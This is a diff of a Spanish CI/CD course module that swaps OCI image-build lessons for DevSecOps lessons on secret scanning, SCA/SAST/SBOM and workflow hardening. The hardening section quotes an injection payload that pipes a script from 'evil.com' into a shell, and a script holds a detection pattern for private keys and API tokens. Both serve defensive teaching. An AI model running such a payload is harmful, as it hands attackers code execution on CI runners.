@@ -1,47 +1,39 @@
-# Módulo 4: Empaquetado OCI reproducible y registro de imágenes en CI
+# Módulo 4: DevSecOps en el pipeline: secretos, SCA, SAST y seguridad de la cadena de suministro
 
-> **Tu punto de partida real:** Ya validas código y contratos API. El siguiente eslabón de la cadena es empaquetar tu aplicación como imagen de contenedor **OCI** dentro del propio pipeline CI de forma rápida, segura e inmutable. Aquí configuras **BuildKit** con caché remota (`type=gha`), generas etiquetas por commit SHA y digest `@sha256`, compilas multi-arquitectura con **`buildx`**, y levantas **entornos efímeros por Pull Request** con limpieza garantizada.
-
-> **De dónde venimos:** En el [Módulo 3: QA, Newman y Jenkins](/curso/cicd/3) cerraste *Colección Newman integrada dentro de un Jenkinsfile declarativo con quality gate JUnit*. Ahora abres `~/labs/cicd/m4` dentro del proyecto **Pipeline de la API** para dar el siguiente paso lógico: **Empaquetado OCI reproducible y registro de imágenes en CI**.
+> **De dónde venimos:** En el [Módulo 3: Artefactos y Contenedores](/curso/cicd/3) dejaste listo en `~/labs/cicd/aurora-ci`: *Script de empaquetado con checksum SHA-256 y workflow de publicación*. Seguimos trabajando dentro de **la misma carpeta `~/labs/cicd/aurora-ci`** de **Pipeline Tienda Aurora (aurora-ci)** (sin borrar nada ni empezar de cero) para dar el siguiente paso: **DevSecOps en el pipeline: secretos, SCA, SAST y seguridad de la cadena de suministro**.
 
 ## Aprende construyendo
 
-### Tema 1: BuildKit en CI con caché remota y etiquetas semánticas inmutables · Intermedio · 35 min
+### Tema 1: Secret Scanning (Gitleaks) y Push Protection antes de llegar al historial · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
 
 #### Objetivos
-Al finalizar este tema podrás:
-- acelerar builds Docker en runners efímeros de CI mediante caché remota de capas BuildKit (`cache-from` / `cache-to: type=gha`);
-- generar metadatos y etiquetas inmutables con `docker/metadata-action` (commit SHA corto, tag SemVer, rama);
-- capturar el **digest `@sha256:...`** exacto producido tras hacer `push` para desplegar bytes verificados.
+Al terminar este tema sabrás:
+- ejecutar gitleaks en cada pr sobre el rango de commits del pr: Rápido (<15 s) y sin falsos positivos de historial viejo
+- activar github secret scanning + push protection en la configuración del repo: Segunda capa del lado servidor
+- añadir un chequeo rápido local de secretos en `scripts/check_secretos.sh`: Verificable desde tu portátil
 
-> **Antes de seguir:** Como cada job de CI nace con un demonio Docker vacío, un `docker build` tradicional vuelve a descargar la imagen base y compilar todas las dependencias desde cero en cada commit.
+> **Antes de empezar:** Una vez que una clave privada entra en un commit público, bots automatizados la prueban en menos de 60 segundos.
 
-> **Problema real:** Tu `Dockerfile` tarda 9 minutos en CI porque cada runner empieza sin caché de capas, y además etiquetan todo como `:latest` o `:prod`: al desplegar dos nodos en distinto momento o intentar revertir, nadie sabe qué código corría ni se puede volver atrás con certeza.
+> **Problema real:** Un token temporal de prueba se cuela en un PR y nadie lo detecta en la revisión humana.
 
-> **Modelo mental:**
-> - **Caché remota de BuildKit (`type=gha` o `type=registry`)** guarda las capas intermedias del `Dockerfile` fuera del runner efímero; al arrancar el siguiente commit, BuildKit descarga únicamente el índice de metadatos y reutiliza las capas intactas igual que en tu portátil.
-> - **Etiqueta + Digest (`sha-<commit>` + `@sha256:...`)** es como ponerle **matrícula única** y **huella digital** a cada imagen: la etiqueta `sha-a1b2c3d` dice qué commit la originó, y el digest `@sha256:...` garantiza que nadie pudo sustituir esa etiqueta en el registro.
+> **Modelo mental:** Activar **Push Protection** en GitHub + **Gitleaks** en CI bloquea credenciales ANTES de que toquen `main`.
 
 #### Cómo funciona
 
 ```mermaid
 flowchart LR
-  Checkout["Codigo + Dockerfile"] --> Meta["docker/metadata-action (tags: sha-123, semver)"]
-  Cache["Caché remota BuildKit (type=gha)"] <-->|"Lee/escribe capas"| Buildx["docker/build-push-action"]
-  Meta --> Buildx
-  Buildx -->|"Push + Outputs digest"| Reg["Registry (GHCR / ECR / Docker Hub)"]
+  Commit["PR con posible token"] --> GL["Gitleaks / Secret Scanning"] -->|"Detecta secreto"| Block["PR bloqueado al instante"]
 ```
 
-1. **Setup obligatorio:** Usa `docker/setup-buildx-action` para habilitar el driver `docker-container`, requisito indispensable para caché remota avanzada (`mode=max`) y exportaciones OCI.
-2. **Modo de caché `mode=max`:** Por defecto `mode=min` solo exporta la capa final; `mode=max` guarda **todas** las capas intermedias incluidas las etapas `builder` de un Dockerfile multi-stage.
-3. **Salida `outputs.digest`:** Captura `${{ steps.build.outputs.digest }}` para inyectar `imagen@sha256:...` en tus manifiestos GitOps o Helm.
+1. **Ejecutar Gitleaks en cada PR sobre el rango de commits del PR:** Rápido (<15 s) y sin falsos positivos de historial viejo.
+2. **Activar GitHub Secret Scanning + Push Protection en la configuración del repo:** Segunda capa del lado servidor.
+3. **Añadir un chequeo rápido local de secretos en `scripts/check_secretos.sh`:** Verificable desde tu portátil.
 
 #### Glosario del tema
-- **`type=gha,mode=max`:** Backend de caché remota de BuildKit que almacena todas las capas intermedias de un Dockerfile (incluidos stages `builder`) directamente en la caché de GitHub Actions.
-- **Image Digest (`@sha256:...`):** Resumen criptográfico inmutable del manifiesto de imagen publicado en un registro OCI.
+- **Secret Scanning:** Análisis automático de patrones y entropía para detectar claves API, tokens y llaves privadas en código.
 
 </details>
 
@@ -50,125 +42,80 @@ flowchart LR
 
 #### Implementación paso a paso
 
-> **Origen del ejemplo:** Proyecto **Pipeline de la API** · Carpeta `~/labs/cicd/m4` · Archivo/entorno `.github/workflows/build-oci.yml` · Estado previo: arrancas limpio en `~/labs/cicd/m4` tras completar la preparación inicial del capítulo · Ejecución: `mkdir -p ~/cicd-lab-m4/.github/workflows && cd ~/cicd-lab-m4`.
+> **Origen del ejemplo:** Proyecto **Pipeline Tienda Aurora (aurora-ci)** · Carpeta única `~/labs/cicd/aurora-ci` · Archivo que creas o editas ahora: `scripts/check_secretos.sh` · Qué tienes listo antes de este paso: ya creados en `~/labs/cicd/aurora-ci`: `scripts/puerta_calidad.sh` · Comando para probarlo: `bash scripts/check_secretos.sh`.
 
-Escribe el workflow reproducible `.github/workflows/build-oci.yml` integrando `setup-buildx-action`, `metadata-action`, caché remota `type=gha,mode=max` y exportación limpia del digest:
+Asegúrate de estar dentro de `~/labs/cicd/aurora-ci` y crea o actualiza `scripts/check_secretos.sh`:
 
 ```bash
-mkdir -p ~/cicd-lab-m4/.github/workflows && cd ~/cicd-lab-m4
-cat <<'EOF' > .github/workflows/build-oci.yml
-name: Build OCI con BuildKit Cache
-on:
-  push:
-    branches: [main]
-    tags: ["v*.*.*"]
-  pull_request:
-    branches: [main]
-
-permissions:
-  contents: read
-  packages: write
-
-jobs:
-  docker:
-    runs-on: ubuntu-latest
-    outputs:
-      image_digest: ${{ steps.build.outputs.digest }}
-    steps:
-      - uses: actions/checkout@v4
-
-      - uses: docker/setup-buildx-action@v3
-
-      - name: Login en GHCR solo fuera de PR de forks
-        if: github.event_name != 'pull_request'
-        uses: docker/login-action@v3
-        with:
-          registry: ghcr.io
-          username: ${{ github.actor }}
-          password: ${{ secrets.GITHUB_TOKEN }}
-
-      - id: meta
-        uses: docker/metadata-action@v5
-        with:
-          images: ghcr.io/${{ github.repository }}
-          tags: |
-            type=sha,prefix=sha-
-            type=semver,pattern={{version}}
-
-      - id: build
-        uses: docker/build-push-action@v6
-        with:
-          context: .
-          push: ${{ github.event_name != 'pull_request' }}
-          tags: ${{ steps.meta.outputs.tags }}
-          labels: ${{ steps.meta.outputs.labels }}
-          cache-from: type=gha
-          cache-to: type=gha,mode=max
-
-      - name: Mostrar digest inmutable generado
-        if: github.event_name != 'pull_request'
-        run: echo "Imagen publicada: ghcr.io/${{ github.repository }}@${{ steps.build.outputs.digest }}"
-EOF
-
-grep -nE "setup-buildx|metadata-action|cache-to:|outputs.digest" .github/workflows/build-oci.yml
+#!/usr/bin/env bash
+set -euo pipefail
+if grep -rnE "BEGIN (RSA|OPENSSH) PRIVATE KEY|AKIA[0-9A-Z]{16}|sk_live_" app/ .github/ 2>/dev/null; then
+  echo "ALERTA: posible secreto detectado" >&2
+  exit 1
+fi
+echo "Escaneo de secretos: 0 hallazgos"
 ```
 
-> **Salida esperada:** En Pull Requests compila y verifica el `Dockerfile` con caché rápida sin hacer `push` contaminante (`push: false`); al entrar a `main` o tag `v*`, publica en GHCR con tag `sha-<commit>` y expone `outputs.digest` (`sha256:...`).
+Ejecuta en tu terminal dentro de `~/labs/cicd/aurora-ci`:
 
-> **Trampa común:** Permitir `push: true` también en `pull_request` desde un fork o rama sin revisar: además de fallar por permisos en forks, cualquiera que abra un PR podría sobrescribir tags en tu registro antes de aprobar el código.
+```bash
+bash scripts/check_secretos.sh
+```
+
+Este chequeo rápido corre en milisegundos y sirve de base antes de añadir Gitleaks completo en GitHub Actions.
+
+> **Salida esperada:**
+> ```text
+> Escaneo de secretos: 0 hallazgos
+> ```
+
+> **Trampa común:** Dejar credenciales de prueba reales en archivos `.test.mjs` pensando que los tests no importan.
 
 > **Si algo falla:**
-> - **Error `denied: permission_denied` al hacer push a `ghcr.io`:** Verifica que incluiste `packages: write` dentro de `permissions:` del workflow o del job.
+> - **Regla:** En tests usa siempre cadenas ficticias evidentes (`"token-ficticio-test"`).
 
 > **Dudas frecuentes:**
-> - *¿Puedo usar este mismo patrón contra AWS ECR local en Floci o ECR real?* Sí: sustituyes el paso `docker/login-action` por `aws-actions/amazon-ecr-login` (o en Floci local apuntas al registry local en puerto correspondiente).
+> - *¿Qué hacer si Gitleaks detecta un secreto que SÍ era real?* Rótalo inmediatamente en el proveedor antes de limpiar el commit.
 
 #### Ejercicio verificable 1
-En `docker/build-push-action` con `cache-to: type=gha`, ¿qué opción debes añadir (`mode=min` vs `mode=max`) si tu `Dockerfile` es multi-stage y quieres cachear también las etapas intermedias `builder`?
+¿Por qué debe activarse tanto el escaneo en CI (Gitleaks) como Push Protection en el servidor Git?
 
-**Respuesta esperada:** mode=max
+**Respuesta esperada:** Porque Push Protection frena el secreto antes siquiera de subirlo al repositorio remoto, y CI añade una capa adicional personalizable
+
 </details>
 
-### Tema 2: Publicación multi-arquitectura con `buildx` hacia registros privados · Intermedio · 35 min
+### Tema 2: SCA (dependencias), SAST (código) y generación de SBOM · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
 
 #### Objetivos
-Al finalizar este tema podrás:
-- compilar imágenes duales **`linux/amd64,linux/arm64`** en CI utilizando `platforms:` en `build-push-action`;
-- comparar cuándo usar **emulación QEMU** frente a **runners nativos separados + `docker buildx imagetools create`** en proyectos pesados;
-- inspeccionar un manifiesto multi-arch publicado mediante `docker buildx imagetools inspect`.
+Al terminar este tema sabrás:
+- bloquear prs solo ante severidades `high`/`critical` con parche disponible: Evita bloquear entregas por avisos informativos sin solución
+- generar un sbom cyclonedx o spdx junto a cada release: Permite responder auditorías Zero-Day en minutos
+- automatizar prs de actualización con renovate o dependabot: Mantiene deuda de parches controlada
 
-> **Antes de seguir:** Muchos servidores cloud modernos (AWS Graviton, Ampere) y portátiles Apple Silicon usan `arm64`, mientras la mayoría de runners CI gratuitos usan `amd64`.
+> **Antes de empezar:** El 80 % de una aplicación moderna son dependencias de terceros. Necesitas vigilar tanto tus propias líneas (SAST) como tus librerías (SCA).
 
-> **Problema real:** Tu equipo compila en CI solo para `linux/amd64`. Meses después migran el clúster Kubernetes a nodos ARM64 Graviton para ahorrar un 30 % en factura cloud y todos los Pods fallan al arrancar con `exec format error`. Cuando añaden `linux/arm64` bajo QEMU para compilar una app Rust o C++ pesada, el build pasa de 3 minutos a 45 minutos por la emulación de CPU.
+> **Problema real:** Una librería transitiva recibe un CVE crítico (tipo Log4Shell) y nadie sabe qué servicios la usan.
 
-> **Modelo mental:** Existen dos estrategias según el peso de compilación:
-> 1. **QEMU (`setup-qemu-action` + `platforms: linux/amd64,linux/arm64`):** Ideal para aplicaciones interpretadas (Node, Python) o compiladores con *cross-compilation* nativa (Go `GOARCH=$TARGETARCH`): un único job genera ambos manifiestos y el OCI Index de golpe.
-> 2. **Runners nativos paralelos + `imagetools create`:** Para C++/Rust/Java nativo pesado, un runner `ubuntu-latest` (`amd64`) compila su digest `@sha256:aaa`, un runner `arm64` nativo compila su digest `@sha256:bbb`, y un tercer paso ligero los une bajo un solo tag multi-arquitectura con `docker buildx imagetools create -t repo/app:1.0 repo/app@sha256:aaa repo/app@sha256:bbb`.
+> **Modelo mental:** **SCA** (Trivy / `npm audit` / Dependabot) vigila CVEs en dependencias; **SAST** (CodeQL / Semgrep) detecta SQLi, XSS o deserialización insegura en tu código; **SBOM** genera el inventario exacto de cada build.
 
 #### Cómo funciona
 
 ```mermaid
 flowchart LR
-  subgraph S1["Opción A: Ligero / Cross-Compile"]
-    QEMU["setup-qemu-action + buildx"] -->|"Push dual"| IndexA["OCI Index (:1.0 -> amd64 + arm64)"]
-  end
-  subgraph S2["Opción B: Pesado nativo (Rust / C++)"]
-    R1["Runner amd64 -> push by-digest"] --> Merge["imagetools create"]
-    R2["Runner arm64 -> push by-digest"] --> Merge
-    Merge --> IndexB["OCI Index (:1.0 -> amd64 + arm64)"]
-  end
+  Code["Tu código"] --> SAST["SAST (CodeQL / Semgrep)"]
+  Deps["Lockfile / Imagen"] --> SCA["SCA (Trivy / Dependabot) + SBOM"]
 ```
 
-1. **Cross-compilation en `Dockerfile`:** Aprovecha los argumentos automáticos de BuildKit `BUILDPLATFORM` y `TARGETARCH` (`FROM --platform=$BUILDPLATFORM golang:1.23`) para compilar en CPU nativa sin emular.
-2. **Push por digest antes de unir:** En la estrategia multi-runner, cada job sube por digest (`--output type=image,push-by-digest=true,name-canonical=true`) sin pisarse el tag.
-3. **Verificación del índice:** `docker buildx imagetools inspect ghcr.io/org/app:1.0` confirma las dos plataformas dentro del manifiesto único.
+1. **Bloquear PRs solo ante severidades `HIGH`/`CRITICAL` con parche disponible:** Evita bloquear entregas por avisos informativos sin solución.
+2. **Generar un SBOM CycloneDX o SPDX junto a cada release:** Permite responder auditorías Zero-Day en minutos.
+3. **Automatizar PRs de actualización con Renovate o Dependabot:** Mantiene deuda de parches controlada.
 
 #### Glosario del tema
-- **OCI Image Index (Manifest List):** Manifiesto padre bajo una sola etiqueta (`:1.0`) que apunta a múltiples digests específicos por arquitectura (`amd64`, `arm64`), permitiendo a Docker/Kubernetes descargar automáticamente el correcto.
-- **`imagetools create`:** Comando de `docker buildx` que ensambla múltiples imágenes ya publicadas por digest en un único OCI Image Index multi-arquitectura.
+- **SCA (Software Composition Analysis):** Análisis de dependencias de código abierto para detectar vulnerabilidades CVE y licencias incompatibles.
+- **SAST:** Análisis estático del código fuente para localizar patrones de vulnerabilidades sin ejecutar la aplicación.
 
 </details>
 
@@ -177,99 +124,75 @@ flowchart LR
 
 #### Implementación paso a paso
 
-> **Origen del ejemplo:** Proyecto **Pipeline de la API** · Carpeta `~/labs/cicd/m4` · Archivo/entorno `Dockerfile` · Estado previo: continúas sobre el trabajo verificado en el **Tema 1** dentro de `~/labs/cicd/m4` · Ejecución: `cd ~/cicd-lab-m4`.
+> **Origen del ejemplo:** Proyecto **Pipeline Tienda Aurora (aurora-ci)** · Carpeta única `~/labs/cicd/aurora-ci` · Archivo que creas o editas ahora: `docs/sast-sca-sbom.md` · Qué tienes listo antes de este paso: ya creados en `~/labs/cicd/aurora-ci`: `scripts/check_secretos.sh` · Comando para probarlo: `test -f docs/sast-sca-sbom.md && echo "Triada DevSecOps documentada"`.
 
-Escribe un `Dockerfile` con cross-compilation limpia usando `$BUILDPLATFORM` y `$TARGETARCH` y su bloque de workflow con `docker/setup-qemu-action`:
+Asegúrate de estar dentro de `~/labs/cicd/aurora-ci` y crea o actualiza `docs/sast-sca-sbom.md`:
 
-```bash
-cd ~/cicd-lab-m4
-cat <<'EOF' > Dockerfile.multi
-# syntax=docker/dockerfile:1
-FROM --platform=$BUILDPLATFORM alpine:3.20 AS prep
-ARG TARGETARCH
-RUN echo "Preparando artefacto para arquitectura destino: $TARGETARCH" > /target.txt
-
-FROM alpine:3.20
-COPY --from=prep /target.txt /etc/target.txt
-CMD ["cat", "/etc/target.txt"]
-EOF
-
-cat <<'EOF' > .github/workflows/multiarch-snippet.yml
-name: Multi-Arch OCI
-on: [workflow_dispatch]
-permissions:
-  contents: read
-  packages: write
-
-jobs:
-  multiarch:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - uses: docker/setup-qemu-action@v3
-      - uses: docker/setup-buildx-action@v3
-      - uses: docker/build-push-action@v6
-        with:
-          context: .
-          file: Dockerfile.multi
-          platforms: linux/amd64,linux/arm64
-          push: false
-          outputs: type=oci,dest=/tmp/multi-oci.tar
-EOF
-
-grep -nE "BUILDPLATFORM|TARGETARCH|setup-qemu|platforms:" Dockerfile.multi .github/workflows/multiarch-snippet.yml
+```markdown
+# Triada DevSecOps en CI
+- **SCA:** Trivy / `npm audit` + Dependabot/Renovate.
+- **SAST:** GitHub CodeQL o Semgrep en PRs.
+- **SBOM:** `syft` o `trivy image --format cyclonedx` adjunto al release.
 ```
 
-> **Salida esperada:** `Dockerfile.multi` ejecuta la fase de preparación directamente en la CPU nativa del runner (`$BUILDPLATFORM`) usando el parámetro `$TARGETARCH`, evitando lentitud de emulación, y `build-push-action` genera el paquete OCI multi-plataforma completo sin fallar por `--load`.
+Ejecuta en tu terminal dentro de `~/labs/cicd/aurora-ci`:
 
-> **Trampa común:** Añadir `load: true` junto a `platforms: linux/amd64,linux/arm64` en `docker/build-push-action`: falla siempre porque el cargador clásico local `docker load` no admite índices multi-arquitectura (usa `push: true` hacia registro o `outputs: type=oci,dest=...` en pruebas).
+```bash
+test -f docs/sast-sca-sbom.md && echo "Triada DevSecOps documentada"
+```
+
+Automatizar SCA + SAST + SBOM convierte la seguridad en parte natural del flujo de entrega.
+
+> **Salida esperada:**
+> ```text
+> Triada DevSecOps documentada
+> ```
+
+> **Trampa común:** Activar un escáner con 500 reglas ruidosas bloqueando PRs desde el día uno: el equipo buscará cómo desactivarlo. Empieza con reglas `HIGH`/`CRITICAL` confiables.
 
 > **Si algo falla:**
-> - **El contenedor falla con `exec /bin/sh: exec format error` en un runner:** Falta ejecutar `docker/setup-qemu-action` antes del build cuando una etapa `RUN` corre binarios de la arquitectura emulada.
+> - **Nota:** En GitHub repos públicos CodeQL es gratuito y se integra directo en la pestaña *Security > Code scanning*.
 
 > **Dudas frecuentes:**
-> - *¿Cuánto pesa un OCI Image Index en el registro?* El índice en sí es apenas unos cientos de bytes JSON apuntando a los digests reales de cada arquitectura; el cliente Docker/Kubernetes descarga **únicamente** las capas de su propia arquitectura.
+> - *¿Qué es DAST?* Pruebas dinámicas de seguridad (como OWASP ZAP) atacando la aplicación ya levantada en staging.
 
 #### Ejercicio verificable 2
-En un `Dockerfile` multi-stage pensado para compilación cruzada rápida en BuildKit, ¿qué argumento automático de `FROM --platform=...` indica la arquitectura nativa del runner donde está compilando?
+¿Qué diferencia clave existe entre un análisis SAST y un análisis SCA en un pipeline DevSecOps?
 
-**Respuesta esperada:** $BUILDPLATFORM
+**Respuesta esperada:** SAST analiza tu propio código fuente buscando fallos de seguridad, mientras SCA audita tus dependencias y librerías de terceros buscando CVEs conocidos
+
 </details>
 
-### Tema 3: Entornos efímeros por Pull Request y limpieza automática al cerrar · Intermedio · 30 min
+### Tema 3: Endurecer tus propios workflows CI (inyección de scripts y pinning por SHA) · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
 
 #### Objetivos
-Al finalizar este tema podrás:
-- automatizar **Preview Environments** (entornos efímeros por PR como `pr-42.preview.ejemplo.com`) en eventos `pull_request: types: [opened, synchronize, reopened]`;
-- garantizar la destrucción automática de recursos y costes cuando el PR se cierra o se fusiona (`pull_request: types: [closed]`);
-- evitar colisiones de nombres y fugas de recursos mediante prefijos deterministas ligados al número de PR.
+Al terminar este tema sabrás:
+- usar siempre `env:` al pasar textos de prs, issues o nombres de rama a scripts `run:`: Neutraliza la inyección de comandos en CI
+- fijar actions externas por sha (`uses: org/action@<sha> # v2`): Inmune a secuestro de tags
+- revisar la seguridad de tus yaml con `actionlint` o `zizmor`: Linters especializados para GitHub Actions
 
-> **Antes de seguir:** Esperar a que diez desarrolladores mezclen sus ramas en un único entorno compartido `staging` para que QA o diseño prueben cambios provoca cuellos de botella constantes y datos mezclados.
+> **Antes de empezar:** El propio pipeline de CI es un objetivo valioso para atacantes porque tiene acceso a publicar paquetes y desplegar a producción.
 
-> **Problema real:** Un equipo crea un workflow que despliega automáticamente un Namespace Kubernetes (o stack Compose/Floci) llamado `pr-${{ github.event.pull_request.number }}` cada vez que se abre o actualiza un PR. Al cabo de tres meses hay 80 Namespaces viejos abandonados consumiendo RAM y dinero porque nadie automatizó su destrucción al cerrar los PRs.
+> **Problema real:** Interpolar `${{ github.event.pull_request.title }}` directo dentro de un `run:` permite ejecutar comandos arbitrarios en el runner si un atacante abre un PR con título malicioso (`"; curl evil.com | sh #`).
 
-> **Modelo mental:** Un **entorno efímero** es como una **habitación de hotel con reserva automática**:
-> - **Check-in (`opened`, `synchronize`, `reopened`):** Creas el Namespace/workspace `pr-42`, despliegas exactamente la imagen compilada para ese PR y publicas la URL en un comentario automático del PR.
-> - **Check-out obligatorio (`closed`):** En el instante en que el PR se fusiona o se cierra, un segundo job escucha `types: [closed]` y ejecuta `kubectl delete namespace pr-42` (o `terraform destroy` del workspace `pr-42`), dejando **cero huella y cero coste** tras el cierre.
+> **Modelo mental:** Dos reglas de hierro para blindar workflows: 1) pasa cualquier dato no confiable de GitHub mediante `env:` (nunca directo en `${{ ... }}` dentro de `run:`), y 2) fija Actions de terceros por su **commit SHA de 40 caracteres**.
 
 #### Cómo funciona
 
 ```mermaid
 flowchart LR
-  Open["PR opened / synchronize"] --> Deploy["Despliega namespace pr-42 + comenta URL en PR"]
-  Close["PR closed (merged o descartado)"] -->|"Disparador obligatorio"| Cleanup["kubectl delete ns pr-42 / destroy workspace"]
+  Bad["run: echo ${{ github.event.issue.title }} (INYECCIÓN!)"] -.-> Good["env: TITLE: ${{ ... }} -> run: echo \"$TITLE\" (SEGURO)"]
 ```
 
-1. **Disparadores separados:** `opened, synchronize, reopened` despliegan o actualizan; `closed` exclusivamente destruye.
-2. **Idempotencia en la limpieza:** Usa `--ignore-not-found` en `kubectl delete` (o `terraform destroy`) por si el entorno no llegó a crearse porque fallaron los tests previos.
-3. **Seguridad en PRs de forks:** Nunca despliegues un entorno efímero ni expongas secretos de despliegue en PRs provenientes de forks externos no confiables (`if: github.event.pull_request.head.repo.full_name == github.repository`).
+1. **Usar siempre `env:` al pasar textos de PRs, issues o nombres de rama a scripts `run:`:** Neutraliza la inyección de comandos en CI.
+2. **Fijar Actions externas por SHA (`uses: org/action@<sha> # v2`):** Inmune a secuestro de tags.
+3. **Revisar la seguridad de tus YAML con `actionlint` o `zizmor`:** Linters especializados para GitHub Actions.
 
 #### Glosario del tema
-- **Entorno efímero (Preview Environment):** Despliegue aislado temporal creado automáticamente para validar un Pull Request y destruido automáticamente al cerrarse.
-- **`types: [closed]`:** Filtro del evento `pull_request` en GitHub Actions que se dispara tanto cuando un PR es mergeado como cuando es cerrado sin merge.
+- **Script Injection en CI:** Vulnerabilidad que permite ejecutar comandos shell arbitrarios en el runner al interpolar entradas externas de GitHub directo en `run:`.
 
 </details>
 
@@ -278,88 +201,44 @@ flowchart LR
 
 #### Implementación paso a paso
 
-> **Origen del ejemplo:** Proyecto **Pipeline de la API** · Carpeta `~/labs/cicd/m4` · Archivo/entorno `preview-up.yml` · Estado previo: continúas sobre el trabajo verificado en el **Tema 2** dentro de `~/labs/cicd/m4` · Ejecución: `cd ~/cicd-lab-m4`.
+> **Origen del ejemplo:** Proyecto **Pipeline Tienda Aurora (aurora-ci)** · Carpeta única `~/labs/cicd/aurora-ci` · Archivo que creas o editas ahora: `docs/hardening-workflows.md` · Qué tienes listo antes de este paso: ya creados en `~/labs/cicd/aurora-ci`: `docs/sast-sca-sbom.md` · Comando para probarlo: `test -f docs/hardening-workflows.md && echo "Hardening workflows listo"`.
 
-Escribe el par de workflows complementarios (`preview-up.yml` y `preview-cleanup.yml`) demostrando el ciclo completo de vida del entorno `pr-<numero>` con guarda contra forks externos y borrado idempotente:
+Asegúrate de estar dentro de `~/labs/cicd/aurora-ci` y crea o actualiza `docs/hardening-workflows.md`:
 
-```bash
-cd ~/cicd-lab-m4
-cat <<'EOF' > .github/workflows/preview-up.yml
-name: Preview Environment Up
-on:
-  pull_request:
-    types: [opened, synchronize, reopened]
-
-permissions:
-  contents: read
-  pull-requests: write
-
-concurrency:
-  group: preview-pr-${{ github.event.pull_request.number }}
-  cancel-in-progress: true
-
-jobs:
-  deploy-preview:
-    if: github.event.pull_request.head.repo.full_name == github.repository
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - name: Simular despliegue en namespace efimero
-        run: |
-          NS="pr-${{ github.event.pull_request.number }}"
-          echo "Desplegando commit ${{ github.sha }} en namespace $NS"
-EOF
-
-cat <<'EOF' > .github/workflows/preview-cleanup.yml
-name: Preview Environment Cleanup
-on:
-  pull_request:
-    types: [closed]
-
-permissions:
-  contents: read
-
-concurrency:
-  group: preview-pr-${{ github.event.pull_request.number }}
-  cancel-in-progress: false
-
-jobs:
-  teardown-preview:
-    if: github.event.pull_request.head.repo.full_name == github.repository
-    runs-on: ubuntu-latest
-    steps:
-      - name: Destruir namespace efimero de forma idempotente
-        run: |
-          NS="pr-${{ github.event.pull_request.number }}"
-          echo "Ejecutando: kubectl delete namespace $NS --ignore-not-found"
-EOF
-
-grep -nE "types:|concurrency:|cancel-in-progress:|--ignore-not-found" .github/workflows/preview-*.yml
+```markdown
+# Hardening de GitHub Actions
+1. `permissions: contents: read` a nivel raíz del workflow.
+2. Nunca interpolar `github.event.pull_request.title` ni `head_ref` directo en `run:`; usar `env:`.
+3. Fijar acciones externas por commit SHA completo.
+4. Evitar `pull_request_target` ejecutando código del fork.
 ```
 
-> **Salida esperada:** `preview-up.yml` usa `cancel-in-progress: true` (si empujas dos commits rápidos al PR, cancela el despliegue viejo y aplica solo el último), mientras `preview-cleanup.yml` usa `cancel-in-progress: false` al cerrarse el PR para no abortar nunca la limpieza final.
+Ejecuta en tu terminal dentro de `~/labs/cicd/aurora-ci`:
 
-> **Trampa común:** Usar `types: [opened, synchronize]` en el workflow de creación por defecto, y olvidar crear el workflow (o job) de `types: [closed]`: cada PR cerrado deja infraestructura huérfana indefinidamente consumiendo CPU, RAM e IPs públicas.
+```bash
+test -f docs/hardening-workflows.md && echo "Hardening workflows listo"
+```
+
+Estas 4 reglas cubren los ataques reales más frecuentes contra pipelines CI/CD modernos.
+
+> **Salida esperada:**
+> ```text
+> Hardening workflows listo
+> ```
+
+> **Trampa común:** Asumir que un título de PR o nombre de rama es texto inofensivo dentro de un bloque `run:`.
 
 > **Si algo falla:**
-> - **El workflow `preview-cleanup.yml` falla cuando el PR falló en el build y nunca llegó a crear el entorno:** Añade siempre `--ignore-not-found` en `kubectl delete` o maneja la ausencia previa sin error para que el cierre del PR termine en verde.
+> - **Herramienta recomendada:** `zizmor` audita tus `.github/workflows/*.yml` detectando inyecciones, permisos excesivos y `pull_request_target` inseguros.
 
 > **Dudas frecuentes:**
-> - *¿Por qué añadimos `head.repo.full_name == github.repository`?* Porque un colaborador externo desde un fork podría abrir un PR modificando el código de la app que correrá en tu clúster de preview; en repositorios públicos, los entornos efímeros automáticos solo deben desplegar ramas internas o requerir etiqueta aprobada por un mantenedor.
+> - *¿Las acciones oficiales `actions/checkout` también pueden pinearse por SHA?* Sí, y Renovate/Dependabot actualizan el SHA automáticamente manteniendo el comentario `# v4`.
 
 #### Ejercicio verificable 3
-Cuando creas un workflow de limpieza automática de entornos efímeros al cerrarse o mergearse un Pull Request, ¿qué valor exacto de `types:` debes escuchar en `on: pull_request:` y qué propiedad `cancel-in-progress` conviene usar en `concurrency`?
+¿Por qué debes pasar `${{ github.event.pull_request.title }}` a través de una variable `env:` en lugar de escribirlo directamente dentro de un comando `run:`?
 
-**Respuesta esperada:** types: [closed] y cancel-in-progress: false
+**Respuesta esperada:** Para evitar vulnerabilidades de inyección de comandos shell si el título del PR contiene comillas o metacaracteres maliciosos
+
 </details>
 
-## Construcción guiada del capítulo
-
-### Comprueba lo construido
-
-Cierra el módulo verificando tus workflows OCI y efímeros:
-1. Confirma el uso de `cache-to: type=gha,mode=max` y captura de `outputs.digest` sin `push` en PRs.
-2. Verifica tu `Dockerfile.multi` usando `$BUILDPLATFORM` y `$TARGETARCH` sin usar `load: true` junto a múltiples plataformas.
-3. Revisa la pareja `preview-up.yml` + `preview-cleanup.yml` asegurando `types: [closed]` y bloqueo contra forks no confiables.
-
-> **Hacia dónde vamos:** Con este capítulo dejaste listo *Workflow de build OCI multi-arch con caché remota, digest inmutable y preview environments* en `~/labs/cicd/m4`. En el [Módulo 5: Despliegues y Flags](/curso/cicd/5) tomarás exactamente esta base para construir **Estrategias de despliegue continuo y Feature Flags**.
+> **Hacia dónde vamos:** Ya tienes listo *Checklist y escaneo automatizado de seguridad integrado en aurora-ci* dentro de `~/labs/cicd/aurora-ci`. En el [Módulo 5: Entornos y OIDC](/curso/cicd/5) continuaremos sobre estos mismos archivos para avanzar a **Entornos protegidos, aprobaciones y autenticación OIDC sin llaves estáticas**.
